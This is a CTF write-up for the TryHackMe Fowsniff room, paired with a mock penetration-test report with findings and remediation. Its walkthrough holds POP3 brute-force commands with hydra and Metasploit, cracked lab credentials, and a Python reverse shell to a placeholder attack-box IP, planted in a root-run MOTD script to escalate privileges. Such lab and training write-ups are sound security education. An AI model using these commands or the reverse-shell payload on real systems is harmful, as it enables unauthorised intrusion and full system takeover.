@@ -1,0 +1,514 @@
+
+FOWSNIFF CTF – TECHNICAL WALKTHROUGH AND PROFESSIONAL SECURITY ASSESSMENT REPORT 
+ 
+TryHackMe: Fowsniff CTF
+Target IP:  10.114.140.17  
+Assessment Type:  Single-host internal penetration test (CTF)  
+Author: Charles Ryan  
+Date:  08 August 2026  
+
+Classification: CTF WriteUp
+
+***
+
+## Table of Contents
+
+1. [CTF Writeup – Technical Walkthrough](#part-1)  
+   1.1. Overview and Objectives  
+   1.2. Methodology and Tools  
+   1.3. Reconnaissance (Nmap)  
+   1.4. Web Enumeration and OSINT  
+   1.5. MD5 Hash Cracking and Credential Lists  
+   1.6. POP3 Brute Force (Hydra / Metasploit)  
+   1.7. POP3 Login and SSH Credential Discovery  
+   1.8. SSH Access and Local Enumeration  
+   1.9. Privilege Escalation via cube.sh and MOTD  
+   1.10. Root Flag and Completion  
+   1.11. Lessons Learned and Portfolio Notes  
+
+2. [Professional Security Assessment Report](#part-2)  
+   2.1. Executive Summary  
+   2.2. Scope and Rules of Engagement (RoE)  
+   2.3. Assessment Methodology  
+   2.4. Findings Summary (Severity Matrix)  
+   2.5. Detailed Findings  
+   2.6. Remediation Roadmap  
+   2.7. Appendix: Tools and Commands Used  
+
+3. [About the Author](#about-the-author)
+
+***
+
+# Part 1 – CTF Writeup (Technical Walkthrough)
+
+## 1.1 Overview and Objectives
+
+- **CTF**: Fowsniff CTF (TryHackMe)   
+- **Difficulty**: Beginner-friendly (ideal for building foundational skills).  
+- **Primary Objectives**:  
+  - Enumerate the target system and identify exposed services.  
+  - Exploit leaked credentials and weak hashing to gain mailbox and SSH access.  
+  - Escalate privileges to root via a misconfigured login banner (MOTD) script.  
+  - Retrieve the final flag as proof of full system compromise.
+
+This challenge maps closely to a **small internal penetration test** where an attacker leverages leaked credentials and server misconfiguration to gain root access.
+
+***
+
+## 1.2 Methodology and Tools
+
+**Methodology**:  
+
+- Reconnaissance → Enumeration → Exploitation → Privilege Escalation → Post-exploitation. [tryhackme](https://tryhackme.com/resources/blog/ctf-practice-for-penetration-testers)
+
+**Key Tools**:  
+
+- `nmap` – service discovery and version detection.  
+- `gobuster` – web directory brute force.  
+- Online MD5 cracking services (CrackStation / Hashkiller).  
+- `hydra` / Metasploit (`auxiliary/scanner/pop3/pop3_login`) – POP3 brute force.  
+- `telnet` / `nc` – POP3 interaction and reverse shell.  
+- `ssh` – remote shell access.  
+- Basic shell commands: `id`, `groups`, `find`, `ls`, `cat`, `nano`, etc.
+
+***
+
+## 1.3 Reconnaissance (Nmap)
+
+**Goal**: Identify the attack surface.
+
+- Commands used:
+
+  ```bash
+  nmap -sV -sC 10.114.140.17
+  nmap -A -p- -sV 10.114.140.17
+  ```
+
+- Findings (typical for Fowsniff):   
+  - 22/tcp – SSH (OpenSSH)  
+  - 80/tcp – HTTP (web application)  
+  - 110/tcp – POP3 (Dovecot)  
+  - 143/tcp – IMAP (Dovecot)
+
+**Failed attempt / lesson**:  
+
+- Early on, I ran `nmap -A -p- -sV` but used the wrong IP, which confused me.  
+- The room hint reminded me to double-check **MACHINE_IP** before blaming the tool.  
+- This reinforced the habit of verifying targets before assuming a scan is broken.
+
+***
+
+## 1.4 Web Enumeration and OSINT
+
+**Goal**: Find hidden directories and leaked information.
+
+- Directory brute-force:
+
+  ```bash
+  gobuster dir \
+    -u http://10.114.140.17 \
+    -w /usr/share/wordlists/dirb/common.txt \
+    -t 50 \
+    -x php,html,txt \
+    -o gobuster-results.txt
+  ```
+
+- Findings:  
+  - Public pages describing a **data breach** at Fowsniff.  
+  - Reference to social media (Twitter) and a Pastebin/GitHub mirror with a **password dump** containing email addresses and MD5 hashes. 
+
+**Failed attempt / lesson**:  
+
+- Initially, I tried guessing admin pages manually instead of using `gobuster`.  
+- This wasted time and missed key hints like `security.txt` and the breach story.  
+- Lesson: Methodical enumeration beats guessing every time.
+
+***
+
+## 1.5 MD5 Hash Cracking and Credential Lists
+
+**Goal**: Convert leaked MD5 hashes into usable credentials.
+
+- Extracted from the dump:  
+  - Email addresses (e.g. `seina@fowsniffcorp`, `baksteen@fowsniffcorp`).  
+  - Corresponding MD5 hashes.
+
+- Created two files:
+
+  ```text
+  USERS → usernames (seina, baksteen, stone, etc.)
+  PASS  → cracked plaintext passwords
+  ```
+
+- MD5 hashes were cracked using online services (CrackStation / Hashkiller).
+
+**Failed attempts / lessons**:
+
+- At first, I tried to “decode” MD5 locally with Python, forgetting that MD5 is a **one-way function** and requires wordlists or online databases.  
+- I also mismatched usernames and passwords, causing brute force failures later.  
+- Lesson: Always verify your `USERS` and `PASS` pairing before brute forcing. 
+
+***
+
+## 1.6 POP3 Brute Force (Hydra / Metasploit)
+
+**Goal**: Confirm valid credentials and gain access to email.
+
+- Hydra command:
+
+  ```bash
+  hydra -L users -P pass pop3://10.114.140.17
+  ```
+
+- Metasploit alternative (room hint):
+
+  ```bash
+  msfconsole
+  use auxiliary/scanner/pop3/pop3_login
+  set RHOSTS 10.114.140.17
+  set USER_FILE /root/users.txt
+  set PASS_FILE /root/pass.txt
+  run
+  ```
+
+- Result:  
+  - Valid POP3 credentials found, e.g. `seina:scoobydoo2`. 
+
+**Failed attempts / lessons**:
+
+- I initially ran `hydra -L users -P pass` but my files were at `/root/users.txt` and `/root/pass.txt`. Path mismatch caused errors.  
+- In Metasploit, I once used `RHOST` instead of `RHOSTS`, which also broke the module.  
+- Lesson: Pay attention to exact option names and file paths.
+
+***
+
+## 1.7 POP3 Login and SSH Credential Discovery
+
+**Goal**: Access mailbox and find SSH-related information.
+
+- POP3 via telnet:
+
+  ```bash
+  telnet 10.114.140.17 110
+  USER seina
+  PASS scoobydoo2
+  LIST
+  RETR 1
+  RETR 2
+  ```
+
+- Findings:  
+  - Email with **temporary SSH password**: `S1ck3nBluff+secureshell`.   
+  - Another email referencing the user **baksteen**, indicating a valid SSH user.
+
+**Failed attempts / lessons**:
+
+- I initially tried SSH as `stone` with the temporary password, which failed.  
+- Only after re-reading the email and matching the sender (`baksteen`) did SSH login succeed.
+
+***
+
+## 1.8 SSH Access and Local Enumeration
+
+**Goal**: Obtain an interactive shell and map local privilege escalation paths.
+
+- SSH command:
+
+  ```bash
+  ssh baksteen@10.114.140.17
+  # password: S1ck3nBluff+secureshell
+  ```
+
+- Once logged in:
+
+  ```bash
+  id
+  groups
+  find / -type f -group users 2>/dev/null
+  ```
+
+- Key discovery:  
+  - `/opt/cube/cube.sh` – writable by the `users` group.  
+  - Scripts in `/etc/update-motd.d/` call this file at SSH login as root. 
+
+**Failed attempts / lessons**:
+
+- I tried `sudo su` as `baksteen` and got “not in sudoers” errors.  
+- This pushed me to look at **group-based file privileges** instead of traditional sudo-based escalation.
+
+***
+
+## 1.9 Privilege Escalation via cube.sh and MOTD
+
+**Goal**: Weaponize the SSH login banner script to obtain a root shell.
+
+1. Confirm write permissions:
+
+   ```bash
+   ls -la /opt/cube/cube.sh
+   ```
+
+2. Edit `cube.sh` as `baksteen`:
+
+   ```bash
+   nano /opt/cube/cube.sh
+   ```
+
+   Replace contents with a Python reverse shell:
+
+   ```bash
+   python3 -c 'import socket,subprocess,os;
+   s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);
+   s.connect(("ATTACK_BOX_IP",1234));
+   os.dup2(s.fileno(),0);
+   os.dup2(s.fileno(),1);
+   os.dup2(s.fileno(),2);
+   subprocess.call(["/bin/sh","-i"]);'
+   ```
+
+3. Start listener on the attack box:
+
+   ```bash
+   nc -lvnp 1234
+   ```
+
+4. Log out and back in via SSH:
+
+   ```bash
+   ssh baksteen@10.114.140.17
+   ```
+
+5. On login, MOTD runs `cube.sh` as root, connecting back to my listener and giving a **root shell**. 
+
+**Failed attempts / lessons**:
+
+- **Connection refused**:  
+  - I mistakenly used the **target IP** instead of my **attack box IP** in the Python command.  
+  - Sometimes the listener was not running before login, so the connection failed.  
+
+- **Not getting root**:  
+  - I executed `cube.sh` manually (`bash /opt/cube/cube.sh`) and only got a shell as `baksteen`.  
+  - Lesson: The script must be executed by **root** via the MOTD mechanism at SSH login, not manually, to get a root shell.
+
+***
+
+## 1.10 Root Flag and Completion
+
+From the reverse shell:
+
+```bash
+id
+cd /root
+ls
+cat flag.txt
+```
+
+This completed the room: full compromise from OSINT and credential abuse through to root-level privilege escalation.
+
+***
+
+## 1.11 Lessons Learned and Portfolio Notes
+
+- **OSINT matters**: Publicly leaked dumps, social media, and even “defaced” pages can be goldmines.  
+- **Credential hygiene**: MD5 hashing and weak passwords are still a major risk.  
+- **Privilege escalation**: Misconfigured scripts executed as root are high-impact vectors.  
+- **Mindset**: Documenting failed attempts and debugging them is a core professional skill.
+
+This writeup demonstrates my ability to:
+
+- Perform structured reconnaissance and enumeration.  
+- Chain multiple weaknesses into a full compromise.  
+- Think like both an attacker and a defender when describing remediation.
+
+***
+
+# Part 2 – Professional Security Assessment Report
+
+## 2.1 Executive Summary
+
+A simulated internal penetration test was performed against the Fowsniff server, a single Linux host exposing SSH, HTTP, POP3, and IMAP services. The assessment demonstrated how an attacker can leverage leaked credentials, weak password hashing, and a misconfigured login banner (MOTD) script to escalate from an unprivileged user to full root access.
+
+**Key outcomes**:
+
+- Attacker obtained valid credentials through OSINT and MD5 hash cracking.  
+- POP3 brute force and email access enabled discovery of SSH credentials.  
+- A writable script executed as root at SSH login allowed privilege escalation to root.  
+- With root access, an attacker could exfiltrate all data, modify configurations, and establish persistent backdoors.
+
+**Overall risk rating**: **High**. The combination of weak authentication and misconfiguration enables complete system compromise with relatively low effort. [tryhackme](https://tryhackme.com/resources/blog/ctf-practice-for-penetration-testers)
+
+***
+
+## 2.2 Scope and Rules of Engagement (RoE)
+
+- **Engagement type**: Single-host internal penetration test (CTF-based simulation).  
+- **Target**:  
+  - Host: Fowsniff CTF machine (IP: 10.114.140.17).  
+  - Services: SSH (22), HTTP (80), POP3 (110), IMAP (143).  
+
+- **Allowed activities**:  
+  - Network scanning and service enumeration.  
+  - Web and service enumeration.  
+  - Credential attacks (dictionary/bruteforce) against POP3/SSH within defined scope.  
+  - Local enumeration and privilege escalation techniques after access.  
+
+- **Out of scope**:  
+  - Attacks against other hosts or infrastructure.  
+  - Denial-of-service or disruptive testing.  
+
+- **Objectives**:  
+  1. Identify exposed services and misconfigurations.  
+  2. Obtain valid credentials to any user service.  
+  3. Escalate privileges to root.  
+  4. Document vulnerabilities and provide remediation steps.
+
+***
+
+## 2.3 Assessment Methodology
+
+The assessment followed a structured offensive methodology aligned with common penetration testing frameworks (e.g. PTES, NIST SP 800-115): [poccraft](https://poccraft.com/security-assessment-report-template/)
+
+1. **Reconnaissance**  
+   - Service discovery and version detection using `nmap`.  
+
+2. **Enumeration**  
+   - Web enumeration with `gobuster`.  
+   - OSINT on data breach, social media, and Pastebin/GitHub dumps.  
+
+3. **Exploitation**  
+   - MD5 hash cracking.  
+   - POP3 brute force using `hydra` and Metasploit.  
+   - POP3 login and email analysis to retrieve SSH credentials.  
+
+4. **Post-exploitation**  
+   - SSH access and local enumeration.  
+   - Privilege escalation via writable MOTD-executed script.  
+
+5. **Reporting**  
+   - Documentation of vulnerabilities, impact, and remediation recommendations.
+
+***
+
+## 2.4 Findings Summary (Severity Matrix)
+
+| ID   | Finding                                             | Severity | Category                  |
+|------|-----------------------------------------------------|----------|---------------------------|
+| F-01 | Weak password hashing (MD5) and credential leakage  | High     | Authentication / Crypto   |
+| F-02 | POP3/IMAP exposed with weak brute-force protections | High     | Network / Email Security  |
+| F-03 | Privilege escalation via writable MOTD script       | Critical | Privilege Escalation      |
+
+**Severity interpretation**:
+
+- **Critical**: Immediate compromise of confidentiality, integrity, and availability; full system takeover possible.  
+- **High**: Significant risk of unauthorized access and data exposure.  
+- **Medium**: Noticeable weaknesses but limited direct impact.  
+- **Low**: Minor issues, usually configuration or hygiene.
+
+***
+
+## 2.5 Detailed Findings
+
+### F-01 – Weak Password Hashing (MD5) and Credential Leakage
+
+- **Affected component**: User password storage.  
+- **Description**:  
+  - Passwords stored as unsalted **MD5** hashes.  
+  - Hashes were easily cracked via public databases, revealing plaintext passwords.  
+- **Impact**:  
+  - Attackers can rapidly recover credentials from leaked hashes.  
+  - Credential reuse enables access to multiple services (POP3, SSH).  
+- **Proof**:  
+  - MD5 hashes from the leak were cracked using online services, producing valid credentials used in subsequent attacks.  
+- **Remediation**:  
+  - Replace MD5 with modern algorithms (bcrypt, scrypt, Argon2) with salt and appropriate work factors.  
+  - Regularly test password hashes against known breach databases.  
+  - Enforce strong password policies and prevent use of known-breached passwords.
+
+***
+
+### F-02 – Exposed POP3/IMAP Services with Weak Protections
+
+- **Affected component**: Email services (POP3/IMAP on ports 110/143).  
+- **Description**:  
+  - POP3/IMAP accessible over the network without strong brute-force defenses.  
+  - No visible rate limiting, account lockout, or MFA.  
+- **Impact**:  
+  - Attackers can perform credential stuffing or brute-force attacks.  
+  - Successful compromise leads to email access, sensitive data exposure, and potential pivot to other systems.  
+- **Proof**:  
+  - `hydra` and Metasploit successfully identified valid POP3 credentials (`seina:scoobydoo2`).  
+- **Remediation**:  
+  - Enforce TLS for email access; disable plaintext POP3/IMAP where possible.  
+  - Implement rate limiting, IP blocking, and account lockout policies.  
+  - Monitor authentication logs and alert on repeated failures.  
+  - Consider MFA or stronger authentication mechanisms for internal mail.
+
+***
+
+### F-03 – Privilege Escalation via Writable MOTD Script (Critical)
+
+- **Affected component**: `/opt/cube/cube.sh` and `/etc/update-motd.d/` scripts.  
+- **Description**:  
+  - Script `/opt/cube/cube.sh` is writable by non-privileged users (`baksteen` via `users` group).  
+  - MOTD scripts in `/etc/update-motd.d/` call `/opt/cube/cube.sh` as **root** on SSH login.  
+  - Attacker replaces script content with a reverse shell to gain root access.  
+- **Impact**:  
+  - Full system compromise: root shell, ability to read/modify all data, install backdoors, and pivot to other systems.  
+- **Proof**:  
+  - After replacing `cube.sh` with a Python reverse shell and re-logging via SSH, a root shell was obtained on the attacker’s listener.  
+- **Remediation**:  
+  - Ensure all scripts in `/etc/update-motd.d/` are owned by root and not writable by other users or groups.  
+  - Avoid executing scripts from writable directories (`/opt`) as root.  
+  - Regularly audit privileged scripts (MOTD, cron, systemd) for improper permissions.  
+  - Implement configuration management and integrity monitoring for critical scripts.
+
+***
+
+## 2.6 Remediation Roadmap
+
+**Short-term (0–30 days)**:
+
+- Immediately rotate all passwords and invalidate tokens associated with leaked accounts.  
+- Enforce TLS for email access; disable plaintext POP3/IMAP if feasible.  
+- Lock down `/opt/cube/cube.sh` and MOTD scripts:  
+  - Change ownership to root.  
+  - Remove group/world write permissions.  
+- Implement basic rate limiting and logging for POP3/IMAP/SSH.
+
+**Medium-term (30–90 days)**:
+
+- Migrate password storage to modern hashing algorithms (bcrypt/Argon2).  
+- Introduce account lockout policies and anomaly detection for repeated failed logins.  
+- Expand monitoring and alerting for authentication anomalies and privilege escalation indicators.
+
+**Long-term (90+ days)**:
+
+- Conduct regular internal penetration tests and CTF-style exercises to keep teams sharp.  
+- Implement configuration management and integrity monitoring for critical system files.  
+- Build a security awareness program focusing on credential hygiene and incident response.
+
+***
+
+## 2.7 Appendix: Tools and Commands Used
+
+- `nmap` – service discovery and version detection.  
+- `gobuster` – web directory brute force.  
+- Online MD5 cracking services (CrackStation / Hashkiller).  
+- `hydra` / Metasploit (`auxiliary/scanner/pop3/pop3_login`) – POP3 brute force.  
+- `telnet` / `nc` – POP3 interaction and reverse shell.  
+- `ssh` – remote shell access.  
+- Shell commands: `id`, `groups`, `find`, `ls`, `cat`, `nano`, etc.
+
+***
+
+# About the Author
+
+Charles Ryan  
+Junior Penetration Tester | Bug Bounty Hunter | Cybersecurity Enthusiast  
+
+- Experience in web and internal network assessments, including OSINT, credential attacks, and privilege escalation.  
+- Active participant in CTF platforms (TryHackMe, HackTheBox) and bug bounty programs.  
+- Passionate about translating offensive findings into clear, actionable remediation for engineering and leadership teams.  
+
+Contact : https://github.com/DevRyan-ops
+
